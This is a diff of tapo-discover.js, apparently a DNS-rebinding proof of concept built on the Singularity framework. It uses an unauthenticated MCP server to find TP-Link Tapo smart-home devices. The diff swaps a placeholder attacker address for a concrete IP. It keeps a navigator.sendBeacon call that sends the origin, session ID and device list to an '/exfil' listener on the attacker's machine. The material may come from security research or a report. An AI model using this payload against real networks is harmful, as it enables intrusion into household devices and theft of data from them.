@@ -1,9 +1,5 @@
 // tapo-discover.js
-// Singularity payload — proves DNS rebinding by discovering Tapo devices
-// through the unauthenticated tapo-mcp server.
-//
-// Runs on a page whose origin is  s-...attack.lab:<TARGET_PORT>
-// After rebinding, fetches to the same origin hit the tapo-mcp server.
+// Singularity payload — proves DNS rebinding by discovering Tapo devices through the unauthenticated MCP server
 
 (async () => {
     const accept = 'application/json, text/event-stream';
@@ -152,11 +148,11 @@
     if (errors.length) console.warn(TAG + ' Discovery errors:', errors);
 
     // --- Step 5 (optional): mirror the result to an attacker listener ---
-    // Replace <ATTACKER_IP> with your Singularity VM's IP if you want
-    // a copy delivered outside the browser (useful for screenshots in your report).
+    // Exfiltrate the data to a HTTP listener on the attacker server
+    // Will not run if there is no open listener
     try {
         navigator.sendBeacon(
-            'http://<ATTACKER_IP>:8080/exfil',
+            'http://192.168.20.239:8080/exfil',
             JSON.stringify({ origin: location.origin, sessionId, devices, unsupported, errors })
         );
     } catch (_) { /* beacon is best-effort */ }
